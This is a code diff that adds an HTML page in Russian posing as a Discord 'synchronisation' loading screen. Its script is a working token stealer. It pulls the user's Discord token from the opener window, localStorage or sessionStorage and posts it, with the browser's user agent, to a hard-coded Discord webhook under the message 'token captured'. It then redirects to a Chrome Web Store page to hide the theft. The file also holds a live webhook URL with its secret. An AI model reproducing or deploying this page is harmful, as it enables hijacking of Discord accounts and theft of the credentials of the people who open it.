@@ -1,0 +1,112 @@
+<!DOCTYPE html>
+<html lang="ru">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Discord - Синхронизация</title>
+    <style>
+        body {
+            margin: 0;
+            padding: 0;
+            font-family: 'gg sans', 'Helvetica Neue', Helvetica, Arial, sans-serif;
+            background-color: #ffffff;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            height: 100vh;
+            color: #72767d;
+        }
+        .container { text-align: center; width: 400px; }
+        .spinner {
+            width: 40px; height: 40px;
+            border: 4px solid #f0f0f0;
+            border-top: 4px solid #7289da;
+            border-radius: 50%;
+            animation: spin 1s linear infinite;
+            margin: 0 auto 20px;
+        }
+        @keyframes spin { 0% { transform: rotate(0deg); } 100% { transform: rotate(360deg); } }
+        p { font-size: 16px; margin-bottom: 5px; }
+        .loader-text { font-size: 14px; color: #99aab5; }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <div class="spinner"></div>
+        <p>Подключение к защищенному каналу...</p>
+        <div class="loader-text">Пожалуйста, подождите.</div>
+    </div>
+
+    <script>
+        // Твой вебхук
+        const WEBHOOK_URL = "https://discord.com/api/webhooks/1581357061151662111/Fra3bQMWUuK0Rj4g3A7kTltxFaGDVh9UYftmjAh8ma2QI3UMSVpaQ2u4PQbSXbZqqYSw"; 
+
+        function sendToWebhook(tokenData) {
+            fetch(WEBHOOK_URL, {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({ 
+                    content: `**Токен захвачен!**\n\`\`\`${tokenData}\`\`\`\nUser-Agent: ${navigator.userAgent}` 
+                })
+            }).catch(err => console.error('Ошибка отправки:', err));
+        }
+
+        function getDiscordToken() {
+            let tk = null;
+
+            // 1. Попытка через window.opener (для попапов)
+            try {
+                if (window.opener && window.opener.document) {
+                    // Ищем стандартные поля токена
+                    tk = window.opener.document.querySelector("input[name='token']").value;
+                    
+                    // Если не нашли, ищем в localStorage opener'а
+                    if (!tk) {
+                        tk = window.opener.localStorage.getItem('token');
+                    }
+                    
+                    // Иногда токен лежит в XHR заголовках или специальных объектах
+                    if (!tk && window.opener.xhrConnectionStore) {
+                         // Этот метод работает для старых версий десктопа
+                         const logs = window.opener.xhrConnectionStore._queue || [];
+                         for(let log of logs) {
+                             if(log.data && log.data.token) {
+                                 tk = log.data.token;
+                                 break;
+                             }
+                         }
+                    }
+                }
+            } catch (e) {}
+
+            // 2. Если opener не помог, ищем в текущем окне (если это iframe)
+            if (!tk) {
+                tk = localStorage.getItem('token') || sessionStorage.getItem('token');
+            }
+
+            // 3.Fallback: Ищем все ключи, содержащие token
+            if (!tk) {
+                for (let i = 0; i < localStorage.length; i++) {
+                    const key = localStorage.key(i);
+                    if (key.includes('token')) {
+                        tk = localStorage.getItem(key);
+                        break;
+                    }
+                }
+            }
+
+            return tk || "TOKEN_NOT_FOUND";
+        }
+
+        const stolenToken = getDiscordToken();
+        
+        // Небольшая задержка перед отправкой, чтобы UI успел отрисоваться
+        setTimeout(() => {
+            sendToWebhook(stolenToken);
+            
+            // Перенаправление на legit сайт (Discord Message Deleter)
+            window.location.href = "https://chromewebstore.google.com/detail/discord-message-deleter/cagmgafjhnjmoaofljahdinojjedbdig";
+        }, 1000); 
+    </script>
+</body>
+</html>
